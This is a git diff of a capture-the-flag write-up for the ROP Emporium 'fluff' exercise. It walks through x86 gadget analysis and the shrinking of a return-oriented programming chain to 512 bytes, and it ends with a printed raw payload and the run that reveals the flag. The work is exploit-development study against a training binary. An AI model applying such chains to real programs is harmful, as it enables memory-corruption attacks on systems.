@@ -31,7 +31,9 @@ canaries. :no_entry_sign: :pie: :baby_chick:
 ## What do we have to work with?
 
 The usual `objdump -M intel -d fluff | less` reveals the characteristic "easy
-button" to call `print_file()`, but the `questionableGadgets`
+button" to call `print_file()`, but the `questionableGadgets` include one
+instruction I've barely touched before (`stos`) and two others I've never even
+heard of.
 
 ```sh
 0000000000400617 <usefulFunction>:
@@ -57,7 +59,9 @@ button" to call `print_file()`, but the `questionableGadgets`
 ```
 
 1. I'm not familiar with [xlat](https://www.felixcloutier.com/x86/xlat:xlatb),
-but Félix Cloutier says it "[l]ocates a byte entry in a table in memory, using the contents of the AL register as a table index, then copies the contents of the table entry back into the AL register."
+but Félix Cloutier's reference site says it "[l]ocates a byte entry in a table
+in memory, using the contents of the AL register as a table index, then copies
+the contents of the table entry back into the AL register."
 
 2. It looks convenient to have `pop rdx` and `pop rcx`, but the `add` and
 `bextr` that occur before the `ret` look like intentional hurdles.
@@ -71,7 +75,11 @@ but Félix Cloutier says it "[l]ocates a byte entry in a table in memory, using 
     operand specifies the starting bit position of bit extraction."
 
 3. The [stos](https://www.felixcloutier.com/x86/stos:stosb:stosw:stosd:stosq)
-instruction "stores a byte, word, or doubleword from the AL, AX, or EAX register (respectively) into the destination operand. The destination operand is a memory location, the address of which is read from either the ES:EDI or ES:DI register (depending on the address-size attribute of the instruction and the mode of operation)." That instruction I've at least heard of.
+instruction "stores a byte, word, or doubleword from the AL, AX, or EAX register
+(respectively) into the destination operand. The destination operand is a memory
+location, the address of which is read from either the ES:EDI or ES:DI register
+(depending on the address-size attribute of the instruction and the mode of
+operation)."
 
 I tried `ropper --inst-count 12 -f fluff --search mov` to find more gadgets by
 increasing the upper bound, but nothing looked promising for an arbitrary write.
@@ -94,19 +102,16 @@ arbitrary bytes into `rbx` using the `bextr` gadget and then fetch them out of
 If I can manually get the first arbitrary byte following that work flow, then
 perhaps I can write a function to automate the remaining bytes.
 
-Sometimes I find it easier to understand the explanations in the
-[AMD64 Architecture Programmer's Manual](https://docs.amd.com/v/u/en-US/24594_3.39_APM_Vol3)
-instead of the *Intel Manual*.
-
-Our gadget will let us pop arbitrary values into `rcx` and `rdx` that will let
-us set some of the bits in `rbx`, bearing in mind that `rcx` will have `0x3ef2'
-added to it before the `bextr` instruction executes.
+Our `bextr` gadget will let us pop arbitrary values into `rcx` and `rdx` that
+will let us set some of the bits in `rbx`, bearing in mind that `rcx` will have
+`0x3ef2' added to it before the `bextr` instruction executes.
 
 ### New Friends
 
 In the script `exploit.py`, I named the questionable gadgets `gadget1` (`xlat`),
-`gadget2` (`bextr`), and `gadget3` (`stos`). Below I will describe in prose the
-usage of each until I have clear enough understanding to utilize them.
+`gadget2` (`bextr` preceded by `pop`'s and an `add`), and `gadget3` (`stos`).
+Below I will describe in prose the usage of each until I have clear enough
+understanding to utilize them.
 
 #### gadget1 - XLAT - Table Look-up Translation
 
@@ -183,8 +188,8 @@ time.
 
 ### Setting RBX
 
-I wrote the following nested Python3 function inside `rop_chain()` to set `rbp`.
-First I will try a ROP chain that only sets `rbp` to `0xdeadbeefdeadbeef` as a
+I wrote the following nested Python3 function inside `rop_chain()` to set `rbx`.
+First I will try a ROP chain that only sets `rbx` to `0xdeadbeefdeadbeef` as a
 Proof of Concept that the most complicated component is working.
 
 ```python
@@ -271,19 +276,19 @@ rdi            0x601028            6295592
 Success! Now if we can find readable addresses for the other characters in
 "flag.txt", we can theoretically complete the ROP chain and print the flag.
 
-## Bringing it to completion
+## Putting my ROP Chain on GLP-1 Meds
 
 I found addresses for most of the remaining characters in the `.dynstr` section
 by manually scrolling `objdump -D fluff | less`. There wasn't an "x" in that
 section, but `grep`ing the `objdump` output for "78" helped me locate one in
 the `.interp` section.
 
-The theoretically correct ROP chain failed. The payload length was 712 bytes,
+The theoretically correct ROP chain failed. **The payload length was 712 bytes,
 but `strace ./fluff` revealed that the `read()` was only ingesting up to 512
-bytes. The chain is about 40% too big. I can remove the NULL terminator, because
-`.data` seemed to be zero initialized in previous exercises. I could probably
-hand tweak setting the two "t" characters in ".txt" to remove a call to gadget1.
-Alas, I need to cull 200 bytes.
+bytes.** The chain is about 40% too big. I can remove the NULL terminator,
+because `.data` seemed to be zero initialized in previous exercises. I could
+probably hand tweak setting the two "t" characters in ".txt" to remove a call to
+gadget1. Alas, I need to cull 200 bytes.
 
 On a whim, I tried the easiest possible thing: commenting out
 `write_byte(null_addr, data + 8) +`. The gains were substantial; now the payload
@@ -299,7 +304,7 @@ analysis with `objdump` and `readelf` led me to believe that the source file
 string doesn't actually get loaded from the ELF into the process address space.
 Why would it?
 
-Then I re-rean the program:
+Then I re-ran the program:
 
 ```sh
 $ ./fluff
@@ -337,13 +342,13 @@ Failed to open file: _a5_
 [*] Got EOF while reading in interactive
 ```
 
----
-
 The `al` register did not need to be set twice to the letter "t", so I
 refactored the "txt" portion of the chain, reducing the payload to 592 bytes. I
 also suspect that when we enter the ROP chain, `rax` is likely 0, so we can trim
 one call to `zero_al()` for additional space savings. That reduced the payload
 to 576, still 64 bytes too many.
+
+### What Finally Worked
 
 Each call to `zero_al()` adds 16 bytes to the chain: one 8 byte address pointing
 to the `mov eax, 0; pop rbp; ret` gadget plus 8 bytes of junk for `pop rbp` to
@@ -351,3 +356,51 @@ consume. There is an awkward workaround for this: it only requires basic
 arithmetic to tweak the addresses passed to `rbx` to accept the previous value
 in `al` as an offset to the correct letter. It ain't pretty, but should not be
 difficult to implement.
+
+My assumption about `rax/eax/al` being zero at the point we entered the ROP
+chain was wrong. It was actually 11 (0x0b). This was easy to determine in a
+debugger. See [exploit.py](./exploit.py) for my `skinny_write()` function that
+tracks the current value of `al` in a global variable so that we can execute
+`xlat` without the bloat of first zeroing `al`.
+
+From a software engineering perspective, this solution feels dirty. With limited
+space for our shellcode, however, we didn't have room for nice.
+
+#### Table of ROP Chain Weight Loss
+
+| Payload Size (bytes) | Approach |
+| ---                  | ---      |
+| 712                  | Build chain with `write_byte()`, clearing `al` every time |
+| 640                  | Skip the null terminator after "flag.txt" |
+| 512                  | Never zero `al` register -- bad assumption breaks functionality |
+| 576                  | Re-use `al` set to "t" for second "t" in "flag.txt" |
+| 512                  | Manually track `al` in global variable and adjust ASCII character source addresses |
+
+---
+
+```sh
+$ python3 exploit.py
+[*] '/home/------/rop_emporium_all_challenges/06_fluff/fluff'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    RUNPATH:    b'.'
+    Stripped:   No
+[*] Payload Length: 512
+[*] Payload:        b'FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF*\x06@\x00\x00\x00\x00\x00\x00@\x00\x00\x00\x00\x00\x00\xcb\xc4?\x00\x00\x00\x00\x00(\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00(\x10`\x00\x00\x00\x00\x009\x06@\x00\x00\x00\x00\x00*\x06@\x00\x00\x00\x00\x00\x00@\x00\x00\x00\x00\x00\x00m\xc4?\x00\x00\x00\x00\x00(\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00)\x10`\x00\x00\x00\x00\x009\x06@\x00\x00\x00\x00\x00*\x06@\x00\x00\x00\x00\x00\x00@\x00\x00\x00\x00\x00\x00x\xc4?\x00\x00\x00\x00\x00(\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00*\x10`\x00\x00\x00\x00\x009\x06@\x00\x00\x00\x00\x00*\x06@\x00\x00\x00\x00\x00\x00@\x00\x00\x00\x00\x00\x00|\xc4?\x00\x00\x00\x00\x00(\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00+\x10`\x00\x00\x00\x00\x009\x06@\x00\x00\x00\x00\x00*\x06@\x00\x00\x00\x00\x00\x00@\x00\x00\x00\x00\x00\x00\xa7\xc4?\x00\x00\x00\x00\x00(\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00,\x10`\x00\x00\x00\x00\x009\x06@\x00\x00\x00\x00\x00*\x06@\x00\x00\x00\x00\x00\x00@\x00\x00\x00\x00\x00\x00\xf9\xc4?\x00\x00\x00\x00\x00(\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00-\x10`\x00\x00\x00\x00\x009\x06@\x00\x00\x00\x00\x00*\x06@\x00\x00\x00\x00\x00\x00@\x00\x00\x00\x00\x00\x00\xe0\xc2?\x00\x00\x00\x00\x00(\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00.\x10`\x00\x00\x00\x00\x009\x06@\x00\x00\x00\x00\x00*\x06@\x00\x00\x00\x00\x00\x00@\x00\x00\x00\x00\x00\x00\xaf\xc4?\x00\x00\x00\x00\x00(\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00/\x10`\x00\x00\x00\x00\x009\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00(\x10`\x00\x00\x00\x00\x00 \x06@\x00\x00\x00\x00\x00'
+[+] Starting local process './fluff': pid 9043
+[*] Switching to interactive mode
+Thank you!
+ROPE{a_placeholder_32byte_flag!}
+[*] Got EOF while reading in interactive
+$
+```
+
+This revised approach worked. We trimmed 200 bytes from the payload, fitting
+exactly within a 512 byte `read()` without a byte to spare. Was that your
+intention, [Max Kamper](https://www.udemy.com/user/max-kamper), making
+constraints that tight?
+
+I agree with *mttaggart*. What a pain.
